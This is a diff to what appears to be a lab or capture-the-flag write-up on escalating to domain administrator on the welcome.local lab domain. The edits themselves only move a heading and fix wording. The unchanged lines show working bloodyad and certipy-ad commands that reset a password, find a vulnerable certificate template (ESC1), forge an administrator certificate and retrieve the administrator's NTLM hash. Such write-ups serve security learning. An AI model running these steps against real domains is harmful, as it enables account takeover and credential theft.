@@ -381,6 +381,8 @@ bloodyad --host 10.0.17.104 -d welcome.local -u i.park -p 'Password123#' set pas
 [+] Password changed successfully!
 ```
 
+## Access as administrator
+
 * I ran `certipy-ad` using the `creds` of the user `svc_ca`
 
 ```
@@ -481,7 +483,7 @@ Certificate Templates
       ESC17                             : Other prerequisites may be required for this to be exploitable. See the wiki for more details.
 ```
 
-* I also run `certpy-ad` without `-stdout` to get `json` and `txt` output
+* I also ran `certpy-ad` without `-stdout` to get `json` and `txt` output
 
 ```
 certipy-ad find -u svc_ca -p 'Password123#' -dc-ip 10.0.17.104 -vuln
@@ -633,10 +635,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 {% endcode %}
 
 * `ESC1` is confirmed
-
-## Access as administrator
-
-* First I requested a `certificate` for the user `administrator`
+* Now I requested a `certificate` for the user `administrator` using `certipy-ad req`
 
 ```
 certipy-ad req -u svc_ca@welcome.local -p 'Password123#' -dc-ip 10.0.17.104 -ca welcome-ca -template welcome-template -upn administrator@welcome.local -target dc01.welcome.local
@@ -656,7 +655,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'administrator.pfx'
 ```
 
-* I used `certpy-ad auth` to authenticate as the user `administrator` using the `certificate` and got `NTLM` hash
+* I used `certpy-ad auth` to authenticate as the user `administrator` using the `certificate` and got `NTLM` hash of `administrator`
 
 ```
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.17.104
